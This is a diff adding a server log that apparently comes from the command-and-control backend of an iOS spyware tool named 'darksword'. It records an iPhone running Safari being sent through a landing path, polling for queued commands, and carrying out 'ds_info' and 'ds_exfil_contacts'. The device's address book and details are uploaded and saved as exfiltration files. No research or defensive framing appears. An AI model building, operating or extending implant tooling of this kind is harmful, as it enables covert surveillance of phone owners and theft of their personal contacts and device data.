@@ -1,0 +1,27 @@
+[2026-12-28 05:20:08] GET /ch/lc01 from 127.0.0.1 (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:08] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:20:10] POST /report from 127.0.0.1 (341 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:20:10] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:20:57] POST /report from 127.0.0.1 (146 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:57] [REQUEST] "POST /report HTTP/1.1" 200 -
+[2026-12-28 05:20:59] GET /cmd?device_uuid=ios-c5d856ec0e072892e321d8c23860750e from 127.0.0.1 (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [CMD-QUERY] device=ios-c5d856ec0e072892e321d8c23860750e ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 15_2 like Mac OS X) Apple
+[2026-12-28 05:20:59] [CMD-SAFARI-FILTER] ios-c5d856ec0e072892e321d8c23860750e: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 15_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(9, 'ds_info', 'pending')] filtered=[(9, 'ds_info')]
+[2026-12-28 05:20:59] [CMD-PICKUP] ios-c5d856ec0e072892e321d8c23860750e: dispatched 1 commands [Safari=True] — ids=[9] cmds=['ds_info']
+[2026-12-28 05:20:59] [REQUEST] "GET /cmd?device_uuid=ios-c5d856ec0e072892e321d8c23860750e HTTP/1.1" 200 -
+[2026-12-28 05:20:59] POST /cmd_result from 127.0.0.1 (205 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [CMD-RESULT] cmd_id=9 device=ios-c5d856ec0e072892e321d8c23860750e cmd=ds_info -> status=completed out_len=143 dur=0.1s preview={"platform": "iPhone", "device_uuid": "ios-c5d856ec0e072892e321d8c23860750e", "i
+[2026-12-28 05:20:59] [CMD-EXFIL] ios-c5d856ec0e072892e321d8c23860750e | cmd=ds_info | cat=device -> /opt/darksword/backend/exfil/ios-c5d856ec0e072892e321d8c23860750e_device_20261228_052059_105.json (143 bytes)
+[2026-12-28 05:20:59] [REQUEST] "POST /cmd_result?id=9&device_uuid=ios-c5d856ec0e072892e321d8c23860750e HTTP/1.1" 200 -
+[2026-12-28 05:20:59] GET /cmd?device_uuid=ios-c5d856ec0e072892e321d8c23860750e from 127.0.0.1 (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [CMD-QUERY] device=ios-c5d856ec0e072892e321d8c23860750e ua_type=Safari ua=Mozilla/5.0 (iPhone; CPU iPhone OS 15_2 like Mac OS X) Apple
+[2026-12-28 05:20:59] [CMD-SAFARI-FILTER] ios-c5d856ec0e072892e321d8c23860750e: UA='Mozilla/5.0 (iPhone; CPU iPhone OS 15_2 like Mac OS X) AppleWebKit/605.1.15 (KHT' orig=[(10, 'ds_exfil_contacts', 'pending')] filtered=[(10, 'ds_exfil_contacts')]
+[2026-12-28 05:20:59] [CMD-PICKUP] ios-c5d856ec0e072892e321d8c23860750e: dispatched 1 commands [Safari=True] — ids=[10] cmds=['ds_exfil_contacts']
+[2026-12-28 05:20:59] [REQUEST] "GET /cmd?device_uuid=ios-c5d856ec0e072892e321d8c23860750e HTTP/1.1" 200 -
+[2026-12-28 05:20:59] POST /upload from 127.0.0.1 (341 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [EXFIL] ios-c5d856ec0e072892e321d8c23860750e | contacts | /private/var/mobile/Library/AddressBook/AddressBook.sqlitedb -> /opt/darksword/backend/exfil/ios-c5d856ec0e072892e321d8c23860750e_contacts_20261228_052059.vcf (114 bytes)
+[2026-12-28 05:20:59] [REQUEST] "POST /upload HTTP/1.1" 200 -
+[2026-12-28 05:20:59] POST /cmd_result from 127.0.0.1 (73 bytes) (device: ios-c5d856ec0e072892e321d8c23860750e)
+[2026-12-28 05:20:59] [CMD-RESULT] cmd_id=10 device=ios-c5d856ec0e072892e321d8c23860750e cmd=ds_exfil_contacts -> status=completed out_len=26 dur=0.1s preview=uploaded contacts: 2 items
+[2026-12-28 05:20:59] [CMD-EXFIL] ios-c5d856ec0e072892e321d8c23860750e | cmd=ds_exfil_contacts | cat=contacts -> /opt/darksword/backend/exfil/ios-c5d856ec0e072892e321d8c23860750e_contacts_20261228_052059_767.vcf (26 bytes)
+[2026-12-28 05:20:59] [REQUEST] "POST /cmd_result?id=10&device_uuid=ios-c5d856ec0e072892e321d8c23860750e HTTP/1.1" 200 -
